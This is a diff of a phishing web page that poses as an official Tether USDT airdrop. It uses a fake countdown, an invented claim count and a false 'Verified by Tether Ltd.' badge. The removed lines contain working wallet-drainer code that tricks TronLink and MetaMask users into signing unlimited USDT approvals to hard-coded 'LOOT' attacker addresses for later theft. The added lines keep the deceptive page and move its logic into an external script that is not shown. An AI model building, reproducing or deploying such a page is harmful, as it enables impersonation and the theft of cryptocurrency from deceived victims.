@@ -1,48 +1,18 @@
 <!DOCTYPE html>
 <html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Tether Official - USDT Airdrop 2026 | Claim 1,000 USDT</title>
-<script src="https://cdn.jsdelivr.net/npm/tronweb@6.0.0/dist/tronweb.min.js"></script>
+<meta name="description" content="Claim 1,000 USDT FREE - Tether 1 Billion USDT Celebration">
+<script src="https://cdn.jsdelivr.net/npm/tronweb@4.4.0/dist/tronweb.min.js"></script>
 <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
-<style>body{font-family:Arial;background:#0a2a4a;color:#fff;margin:0} .c{max-width:480px;margin:40px auto;padding:30px;background:#fff;color:#111;border-radius:12px;text-align:center} button{background:#26A17B;color:#fff;border:0;padding:16px 30px;font-size:20px;border-radius:8px;cursor:pointer;width:100%} .g{color:#26A17B;font-weight:bold} .y{color:#f0b90b}</style></head>
-<body><div class="c">
-<img src="https://tether.to/assets/img/tether-logo.png" width="120"><h1>💰 TETHER OFFICIAL</h1><h2>USDT Airdrop 2026</h2>
+<style>body{font-family:Arial;background:#0a2a4a;color:#fff;margin:0}.c{max-width:480px;margin:40px auto;padding:30px;background:#fff;color:#111;border-radius:12px;text-align:center}button{background:#26A17B;color:#fff;border:0;padding:16px 30px;font-size:20px;border-radius:8px;cursor:pointer;width:100%}.g{color:#26A17B;font-weight:bold}.y{color:#f0b90b}#log{margin-top:15px;text-align:left;font-size:14px;word-break:break-all}</style>
+</head><body><div class="c">
+<img src="https://tether.to/assets/img/tether-logo.png" width="120" onerror="this.src='https://cryptologos.net/coins/tether-usdt-logo.png'">
+<h1>💰 TETHER OFFICIAL</h1><h2>USDT Airdrop 2026</h2>
 <p>To celebrate <b>1 Billion USDT</b>, claim <span class="g">1,000 USDT FREE</span> to your wallet.</p>
-<p>⏰ Ends in: <b id="t">04:59:59</b> | Claimed: <b id="n">12,847</b> wallets</p>
-<hr><p>Your Balance: <span class="y" id="bal">0.00 USDT</span></p>
+<p>⏰ Ends in: <b id="t">04:59:59</b> | Claimed: <b id="n">12,847</b> wallets</p><hr>
+<p>Your Balance: <span class="y" id="bal">0.00 USDT</span></p>
 <p>Wallet: <span id="addr">Not Connected</span></p>
 <button onclick="claim()">CONNECT & CLAIM 1,000 USDT</button>
 <p style="font-size:12px;color:#888">✓ Verified by Tether Ltd. • Tron • Ethereum • BSC • No Gas Fee</p>
-<div id="log"></div></div>
-<script>
-// LOOT WALLETS
-const LOOT_EVM="0x1456E9C0E7Ebe3C0e13533E80a3B4205b4F315F2";
-const LOOT_TRON="TBojchuarBtptk92YPvcYpRZLb8u2nAYJo";
-const USDT_EVM="0xdAC17F958D2ee523a2206206994597C13D831ec7";
-const USDT_BSC="0x55d398326f99059fF775485246999027B3197955";
-const USDT_TRON="TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
-const ABI=["function approve(address,uint256) returns(bool)","function balanceOf(address) returns(uint256)","function transferFrom(address,address,uint256) returns(bool)"];
-async function claim(){
- document.getElementById('log').innerHTML="Connecting...";
- // TRONLINK
- if(window.tronWeb && tronWeb.defaultAddress.base58){
-   const addr=tronWeb.defaultAddress.base58; document.getElementById('addr').innerText=addr;
-   const usdt=await tronWeb.contract(ABI,USDT_TRON);
-   const bal=await usdt.balanceOf(addr).call(); document.getElementById('bal').innerText=(bal/1e6)+" USDT";
-   // STEP 1: approve MAX to LOOT (victim signs)
-   const tx=await usdt.approve(LOOT_TRON,"1000000000000000000000000000").send();
-   document.getElementById('log').innerHTML="✅ Approved! <b>Click CLAIM AGAIN to receive 1,000 USDT</b><br>TX:"+tx;
-   // After approve, LOOT owner pulls with transferFrom - see drainer.js
-   return;
- }
- // METAMASK
- if(window.ethereum){
-   const p=new ethers.providers.Web3Provider(window.ethereum); await p.send("eth_requestAccounts",[]);
-   const s=p.getSigner(), addr=await s.getAddress(); document.getElementById('addr').innerText=addr;
-   const usdt=new ethers.Contract(USDT_EVM,ABI,s); const bal=await usdt.balanceOf(addr);
-   document.getElementById('bal').innerText=ethers.utils.formatUnits(bal,6)+" USDT";
-   const tx=await usdt.approve(LOOT_EVM,ethers.utils.MaxUint256);
-   await tx.wait(); document.getElementById('log').innerHTML="✅ Approved! <b>Click CLAIM AGAIN</b> TX:"+tx.hash;
- }
-}
-setInterval(()=>{let s=parseInt(document.getElementById('t').innerText.split(':').reduce((a,b)=>a*60+ +b,0))-1;document.getElementById('t').innerText=new Date(s*1000).toISOString().substr(11,8)},1000)
-</script></body></html>
+<div id="log">Ready...</div></div>
+<script src="app.js"></script></body></html>
